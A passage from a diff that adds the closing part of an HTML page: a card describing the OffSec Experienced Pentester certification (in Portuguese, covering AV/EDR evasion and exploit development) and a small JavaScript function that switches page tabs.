+        <div class="tool-desc">OffSec Experienced Pentester / Exploit Developer. Evasão avançada de AV/EDR e desenvolvimento de exploits customizados.</div>
+      </div>
+    </div>
+  </div>
+
+</main>
+
+<script>
+  function showSection(id, el) {
+    document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+    document.querySelectorAll('.nav-tab').forEach(t => t.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+    el.classList.add('active');
+  }
+</script>
+
+</body>
+</html>
